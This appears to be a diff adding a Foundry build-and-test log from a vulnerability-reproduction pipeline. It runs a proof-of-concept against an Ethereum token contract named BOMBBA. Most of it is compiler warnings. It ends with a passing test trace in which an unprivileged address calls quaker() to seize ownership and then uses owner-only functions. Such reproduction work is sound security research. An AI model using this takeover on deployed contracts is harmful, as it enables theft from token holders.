@@ -1,0 +1,121 @@
+### ac_cve_extra__ethereum_0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de start 2026-12-03T15:57:57+00:00
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1623:75:
+     |
+1623 |     function assertNotEq(string[] calldata left, string[] calldata right, string calldata error) external pure;
+     |                                                                           ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1629:73:
+     |
+1629 |     function assertNotEq(bytes[] calldata left, bytes[] calldata right, string calldata error) external pure;
+     |                                                                         ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1632:55:
+     |
+1632 |     function assertNotEq(uint256 left, uint256 right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1638:53:
+     |
+1638 |     function assertNotEq(int256 left, int256 right, string calldata error) external pure;
+     |                                                     ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1644:55:
+     |
+1644 |     function assertNotEq(address left, address right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1650:55:
+     |
+1650 |     function assertNotEq(bytes32 left, bytes32 right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1656:41:
+     |
+1656 |     function assertTrue(bool condition, string calldata error) external pure;
+     |                                         ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (4591): There are more than 256 warnings. Ignoring the rest.
+Warning: Defining constructors as functions with the same name as the contract is deprecated. Use "constructor(...) { ... }" instead.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:54:3: Warning: Defining constructors as functions with the same name as the contract is deprecated. Use "constructor(...) { ... }" instead.
+  function Ownable() public {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:74:5: Warning: Invoking events without "emit" prefix is deprecated.
+    OwnershipTransferred(owner, newOwner);
+    ^-----------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:133:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Transfer(msg.sender, _to, _value);
+    ^-------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:152:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Transfer(_from, _to, _value);
+    ^--------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:168:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Approval(msg.sender, _spender, _value);
+    ^------------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:201:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
+    ^-----------------------------------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:222:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
+    ^-----------------------------------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:248:7: Warning: Invoking events without "emit" prefix is deprecated.
+      Transfer(wallet, buyer, tokenAmount); 
+      ^----------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol:255:9: Warning: Invoking events without "emit" prefix is deprecated.
+        Transfer(buyer, wallet, tokenAmount);
+        ^----------------------------------^
+Warning: AST source not found for /ws/c4/ac_cve_extra__ethereum_0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de/contracts/ethereum/cve_access_control/0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de_BOMBBA/BOMBBA.sol
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_cve_extra__ethereum_0x5abc07d28dcc3b60a164d57e4e3981a090c5d6de/BOMBBA_poc.t.sol:BOMBBA_poc
+[PASS] test_quaker_attackerTakesOwnership() (gas: 181734)
+Traces:
+  [181734] BOMBBA_poc::test_quaker_attackerTakesOwnership()
+    ├─ [2633] BOMBBA::owner() [staticcall]
+    │   └─ ← [Return] 0x000000000000000000000000000000000000d0D0
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [23992] BOMBBA::transferOwnership(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Revert] EvmError: Revert
+    ├─ [0] VM::assertFalse(false, "privileged call blocked before") [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [93229] BOMBBA::quaker(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true, "unprivileged call to quaker succeeds") [staticcall]
+    │   └─ ← [Return]
+    ├─ [2633] BOMBBA::owner() [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000Bad
+    ├─ [0] VM::assertEq(0x0000000000000000000000000000000000000Bad, 0x0000000000000000000000000000000000000Bad, "attacker is now owner") [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [26119] BOMBBA::transferOwnership(0x0000000000000000000000000000000000000Bad)
+    │   ├─ emit OwnershipTransferred(previousOwner: 0x0000000000000000000000000000000000000Bad, newOwner: 0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true, "privileged call allowed after") [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 725.42µs (194.80µs CPU time)
+
+Ran 1 test suite in 11.77ms (725.42µs CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
